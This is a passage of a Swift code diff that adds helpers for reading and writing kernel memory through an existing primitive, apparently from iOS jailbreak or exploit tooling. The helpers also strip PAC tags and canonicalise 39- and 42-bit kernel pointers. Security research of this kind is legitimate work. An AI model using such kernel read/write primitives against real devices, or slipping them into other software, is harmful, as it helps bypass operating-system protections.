+            return RPJKrwKwrite(address, base, data.count)
+        }
+        return status == RPJKrwStatusOKValue()
+    }
+
+    private static func readKernelU64(_ address: UInt64) -> UInt64? {
+        guard let data = readKernelBytes(address, 8) else { return nil }
+        return le64(data, 0)
+    }
+
+    private static func readKernelU32(_ address: UInt64) -> UInt32? {
+        guard let data = readKernelBytes(address, 4) else { return nil }
+        return le32(data, 0)
+    }
+
+    private static func dataU64(_ value: UInt64) -> Data {
+        var little = value.littleEndian
+        return withUnsafeBytes(of: &little) { Data($0) }
+    }
+
+    private static func le32(_ data: Data, _ offset: Int) -> UInt32? {
+        guard offset >= 0, offset + 4 <= data.count else { return nil }
+        return data.withUnsafeBytes { raw -> UInt32 in
+            raw.loadUnaligned(fromByteOffset: offset, as: UInt32.self).littleEndian
+        }
+    }
+
+    private static func le64(_ data: Data, _ offset: Int) -> UInt64? {
+        guard offset >= 0, offset + 8 <= data.count else { return nil }
+        return data.withUnsafeBytes { raw -> UInt64 in
+            raw.loadUnaligned(fromByteOffset: offset, as: UInt64.self).littleEndian
+        }
+    }
+
+    // MARK: Адреса ядра (39/42-битные, со снятием PAC-меток)
+
+    private static func pointerBits(kernelBase: UInt64) -> UInt32 {
+        return (kernelBase >> 40) == 0xffffff ? 39 : 42
+    }
+
+    private static func canonicalPointer(_ raw: UInt64, kernelBase: UInt64) -> UInt64 {
+        guard raw != 0, kernelBase != 0 else { return 0 }
+        let bits = pointerBits(kernelBase: kernelBase)
+        let mask = (UInt64(1) << bits) - 1
+        var value = raw & mask
+        if value & (UInt64(1) << (bits - 1)) != 0 {
+            value |= ~mask
+        }
+        return value
+    }
+
+    private static func isKernelAddress(_ raw: UInt64, kernelBase: UInt64) -> Bool {
+        guard raw != 0, kernelBase != 0 else { return false }
+        let canonical = canonicalPointer(raw, kernelBase: kernelBase)
+        return (canonical >> 48) == 0xffff
+    }
+}
